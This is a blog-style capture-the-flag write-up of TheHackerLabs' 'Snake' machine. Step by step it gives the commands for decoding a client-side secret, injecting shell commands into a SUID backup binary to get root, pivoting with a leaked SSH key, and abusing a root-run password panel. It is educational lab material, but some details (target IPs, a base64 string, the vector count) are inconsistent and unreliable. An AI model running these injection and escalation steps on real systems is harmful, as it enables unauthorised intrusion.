@@ -1,0 +1,311 @@
+---
+title: Resolution Snake challenge
+cover: '@/assets/padlock.png'
+date: '2026-12-09'
+draft: false
+tags: ['hacking', 'docker', 'thehackerlabs']
+summary: "The Snake machine from TheHackerLabs is a machine that features three exploitation vectors: client-side web, a vulnerable SUID binary, a Docker container escape, pivoting via SSH keys, and the abuse of an internal web service running with root privileges."
+---
+import Figure from "@/components/Figure.astro"
+import figureExample from "@/assets/padlock.png"
+
+
+
+## Snake - TheHackerLabs
+
+![](attachment/5ca57560b36765068f81b0a547989428.png)
+
+This is a machine of TheHackerLabs with level easy-medium
+
+
+The "Snake" machine features five exploitation vectors: a client-side web vulnerability, a vulnerable SUID binary, a Docker container escape, pivoting via SSH keys, and the abuse of an internal web service running with root privileges.
+
+Although the challenge is rated as "easy," I must admit that, for me at least, figuring out how to proceed with the Docker portion was quite difficult. Once that hurdle was cleared, however, the rest of the challenge was much more straightforward.
+
+Let's dive into the challenge.
+
+
+## 1. Initial recon
+
+The initial Nmap scan didn't reveal many open ports. First, I checked the SSH service for vulnerabilities, but I didn't find any. 
+
+
+````bash
+sudo nmap -sC -sV  -p- 192.168.169.131
+
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-09 03:07 CET
+Nmap scan report for 192.168.69.131
+Host is up (0.00049s latency).
+Not shown: 65532 closed tcp ports (reset)
+PORT     STATE SERVICE VERSION
+22/tcp      open  ssh           OpenSSH 10.2p1 Ubuntu 2ubuntu3.6 (Ubuntu Linux; protocol 2.0)
+80/tcp      open  http          nginx 1.28.3 (Ubuntu)
+   |_http-server-header:    nginx/1.28.3 (Ubuntu)
+   |_http-title: SNAKE ::    thl arcade
+2222/tcp open  ssh              OpenSSH 9.6p1 Ubuntu 3ubuntu13.20 (Ubuntu Linux; protocol 2.0)
+|   ssh-hostkey:
+|_     256 35:ae:5d:50:32:a8:52:99:6e:75:d0:89:df:be:bd:c7 (ED25519)
+MAC Address: 00:0C:29:25:36:D5 (VMware)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 22.21 seconds
+````
+
+
+My next step was to open the browser and try to connect to http://192.168.69.131
+
+![](attachment/1058928a6f962c5498b01673a68971b8.png)
+
+I decided to play for a few minutes; the game is really addictive. Once I understood how the game works, my next step was to analyze the site with Burp Suite.
+
+![](attachment/ec73cf9d026453153e5f89f1498edf14.png)
+
+
+
+I checked for hidden directories, but I didn't find anything interesting. Only one thing caught my attention, game.js, so I decided to analyze it in depth.
+
+![](attachment/bc7d343cb8358e6537ff5a23572ce472.png)
+
+The challenge's page (snake arcade) loads a `game.js` that hides a "season prize" encrypted client-side:
+
+```javascript
+var PRIZE_B64 = "AXEHegoIHxcTFXoeH3oOHxcKFQgbHht6Hh8JGBYVCw8fGx4VUHp6enp3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d1B6enp6LykvOygzNXp6YHo0NTIyamhoUHp6enoqOykpLTUoPnpgejApOWM1bWNiCzULDFBQenp6eikpMno0NTIyamhoGmtqdGp0aHRrbmp6dyp6aGhoaFB6enp6cjV6Ljs3ODM/NGB6KSkyejQ1MjJqaGgaKTQ7MT90LjI2encqemhoaGhzUFB6enp6CT8oLDM+NSh6Pj96Ki80Li87OTM1ND8pej4/Nno7KDk7Pj90ehQ1ejY1ejk1Nyo7KC47KXQ=";
+var PRIZE_K = 0x5a;
+
+function reveal() {
+  var raw = atob(PRIZE_B64);
+  var out = "";
+  for (var i = 0; i < raw.length; i++) {
+    out += String.fromCharCode(raw.charCodeAt(i) ^ PRIZE_K);
+  }
+  ...
+}
+```
+
+The prize only unlocks client-side after reaching 1000 points in the game, but since it's a client-side protection, it can be decoded directly without playing:
+
+```python
+import base64
+b64 = "AXEHegoIHxcTFXoeH3oOHxcKFQgbHht6Hh8JGBYVCw8fGx4VUHp6enp3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d1B6enp6LykvOygzNXp6YHo0NTIyamhoUHp6enoqOykpLTUoPnpgejApOWM1bWNiCzULDFBQenp6eikpMno0NTIyamhoGmtqdGp0aHRrbmp6dyp6aGhoaFB6enp6cjV6Ljs3ODM/NGB6KSkyejQ1MjJqaGgaKTQ7MT90LjI2encqemhoaGhzUFB6enp6CT8oLDM+NSh6Pj96Ki80Li87OTM1ND8pej4/Nno7KDk7Pj90ehQ1ejY1ejk1Nyo7KC47KXQ="
+raw = base64.b64decode(b64)
+key = 0x5a
+out = ''.join(chr(c ^ key) for c in raw)
+print(out)
+```
+
+Output:
+
+```
+[+] SEASON PRIZE UNLOCKED
+    user     : nohh022
+    password : jsc9o798QoQV
+
+    ssh nohh022@10.0.2.140 -p 2222
+    (or also: ssh nohh022@snake.thl -p 2222)
+```
+
+The host/port shown here (`10.0.2.140:2222`) turned out to be unreachable and a decoy (an internal network not routable from the attacker); what actually mattered were the credentials **`nohh022:jsc9o798QoQV`**, valid for the initial SSH access.
+
+## 2. Initial access (SSH)
+
+With the credentials obtained, direct SSH access into the challenge's container as an unprivileged user:
+
+```bash
+ssh -vv -p 2222 nohh022@192.168.69.69
+# password: jsc9o798QoQV
+```
+
+Resulting prompt: `nohh022@snake-jail:~$` (the hostname `snake-jail` already hints that this is a container).
+
+Finally I got the first flag.
+
+## 3. Enumeration as an unprivileged user
+
+In the user's home directory there is a `notas.txt`, with explicit hints about the privilege escalation vector:
+
+```
+maintenance notes - nohh022
+--------------------------------
+[x] restart the scoreboard service (systemctl restart arcade)  -> done
+[x] rotate the /var/backups log
+[ ] review snakectl with the security team
+
+I'm told the backup binary (/usr/local/bin/snakectl) is still
+unpatched. It has CVE-2026-123158: apparently any command can be
+smuggled in through the directory parameter, and the binary
+runs as root (SUID). Nobody has looked into it yet...
+
+Also note: the recovery envelope for the REAL server (the one
+outside the container) lives in /root on this machine, but that
+directory can only be read by root.
+```
+
+This points directly to a SUID binary (`/usr/local/bin/snakectl`) vulnerable to command injection, and confirms upfront that the machine runs inside a container that will later need to be escaped/pivoted from.
+
+> [!NOTE]
+>  The CVE-2026-123158 it actually corresponds to a vulnerability with SSH, not one in a backup tool called snakectl.
+>  
+
+
+## 4. Escalating to root inside the container (CVE-2026-123158)
+
+Confirming the SUID bit and its usage:
+
+```bash
+ls -la /usr/local/bin/snakectl
+/usr/local/bin/snakectl
+# snakectl 1.4 - backup manager
+# usage: snakectl backup <directory>
+```
+
+`snakectl backup <directory>` packages that directory with `tar` internally (`tar -czf /var/backups/snake-%ld.tgz %s`), concatenating the argument without sanitizing it. Injection tests on the directory parameter:
+
+```bash
+snakectl backup "/tmp; id"      # works
+snakectl backup "/tmp && id"    # works
+snakectl backup "/tmp | id"     # works
+```
+
+All three return the output of `id` as `uid=0(root) gid=0(root)...`, confirming RCE as root via the SUID bit. To get an interactive privileged shell:
+
+```bash
+/usr/local/bin/snakectl backup  "/tmp; /bin/bash -p"
+```
+
+The `-p` flag is key: it stops bash from resetting the effective UID/GID when it detects real ≠ effective, preserving the root privileges inherited from the SUID bit. Confirmation:
+
+```bash
+id
+whoami
+# root
+```
+
+## 5. Post-exploitation: detecting the Docker container
+
+The hostname `snake-jail` was already suspicious. Several checks confirm an **unprivileged** Docker container:
+
+```bash
+cat /proc/self/status | grep Cap
+# CapEff: 00000000a80425fb  -> missing CAP_SYS_ADMIN (bit 21): not --privileged
+
+ls -la /dev/
+# only basic devices (null, zero, random, tty...), nothing from the host
+
+findmnt /sys/fs/cgroup
+# cgroup2 mounted 'ro' with nsdelegate -> rules out the classic release_agent escape
+
+ls -la /var/run/docker.sock 2>/dev/null
+# doesn't exist
+```
+
+In `/root` there's a `LEEME.txt`, the "recovery envelope" mentioned in the notes:
+
+```
+==============================
+RECOVERY ENVELOPE :: snake arcade
+Scoreboard server (container)
+==============================
+
+Arcade service account (base64):
+   bm9oDAyMjpqc2M5bzc5OFFvUVY=
+==============================
+```
+
+Decoding it turned out to be the same credential `nohh022:jsc9o798QoQV` already used for initial access — a decoy/confirmation, not a new credential. The real pivoting path was elsewhere (next section).
+
+## 6. Pivoting: SSH backup key
+
+Reviewing `/root` in full as root (not just `/root/.ssh`) turns up a key forgotten in a backup:
+
+```bash
+find /root -type f
+# /root/.bashrc
+# /root/.profile
+# /root/LEEME.txt
+# /root/.ssh_backup/dherediat_id_rsa.b64
+# /root/.ssh/known_hosts
+```
+
+Decoding the key:
+
+```bash
+base64 -d /root/.ssh_backup/dherediat_id_rsa.b64 > /tmp/dherediat_id_rsa
+chmod 600 /tmp/dherediat_id_rsa
+ssh-keygen -y -f /tmp/dherediat_id_rsa
+# ssh-ed25519 AAAA... dherediat@snake.thl
+```
+
+The key has no passphrase, and its comment reveals the target user (`dherediat`) and host (`snake.thl`). Successful connection, pivoting from the container to the real host:
+
+```bash
+ssh -i /tmp/dherediat_id_rsa dherediat@snake.thl
+```
+
+(The hostname resolved correctly within the lab environment; it was necessary to add it to `/etc/hosts` on the attacker machine, pointing to the VM's real IP.)
+
+## 7. Final escalation: GCC panel with root privileges
+
+Now on the real host as `dherediat` (no sudo), enumerating ports and processes reveals the final service:
+
+```bash
+id          # dherediat, no extra groups
+sudo -l     # "may not run sudo on SNAKE"
+ss -tlnp
+# 127.0.0.1:8080  <- loopback only
+ps aux | grep app.py
+# root  944  /usr/bin/python3 /usr/local/gcc/app.py
+```
+
+An internal web service, reachable only from localhost, running as **root**. Querying it:
+
+```bash
+curl -s http://127.0.0.1:8080/
+# <title>GCC :: password manager</title>
+# POST /login form (user, password)
+```
+
+**GCC = "Gestor de Cambio de Contraseñas" (Password Change Manager)**, internal access. There's also a suspicious file in `dherediat`'s home:
+
+```bash
+ls -la ~
+# pisha.pdf (37 KB)
+file ~/pisha.pdf
+# PDF document, version 1.7 -> password protected
+```
+
+To unlock the protected PDF, the file was uploaded to the online tool [iLovePDF — Unlock PDF](https://www.ilovepdf.com/es/desbloquear_pdf), which cracked the password and returned the PDF already unlocked, with no protection.
+
+Result: the PDF contained the pair **`dherediat:Sn4ke_Adm1n!fFU1`**.
+
+Since the GCC panel only listens on loopback, access was gained via an SSH tunnel to use it from the browser (necessary for the form to submit the POST correctly, avoiding bash escaping issues with `!`):
+
+```bash
+ssh -i /tmp/dherediat_id_rsa -L 8080:127.0.0.1:8080 dherediat@snake.thl
+# and in the browser: http://127.0.0.1:8080/
+```
+
+Logging in with `dherediat` / `Sn4ke_Adm1n!fFU1` → access granted to the panel, which allows **changing root's password**. After setting a new password from the panel:
+
+![](attachment/cec24a80be040ef9fe6ced0d916e23f5.png)
+
+
+
+```bash
+su root
+# (new password set in the panel)
+```
+
+Root access confirmed on the real host, closing the complete chain on the machine and finally I got the second flag.
+
+## 8. Conclusion
+
+Snake chains five independent failures, each one sufficient on its own to keep progressing:
+
+- **"Encrypted" client-side secret**: the game's prize was only protected by XOR + base64 in JavaScript, trivially decodable without ever running the game.
+- **SUID binary with unsanitized input**: `snakectl` built a shell command by concatenating the user's argument, allowing command injection as root (CVE-2026-123158).
+- **Unencrypted sensitive material in backups**: a passphrase-less SSH private key was left forgotten in a backup (`/root/.ssh_backup/`), allowing a pivot from the container to the host.
+- **Insufficient defense in depth on the host**: an internal admin panel (GCC) with root privileges, protected only by a login and by being bound to loopback, was enough to escalate once reached.
+- **Misleading credential reuse/obfuscation**: the "recovery envelope" in `/root` reused the same initial credential as a decoy, while the PDF's real password was independent and required cracking.
+
+**Main takeaway**: no single component was critical on its own, but the full chain (web → SUID → container → backup → host → admin panel) allowed full compromise, from an unprivileged user to root on the real server.
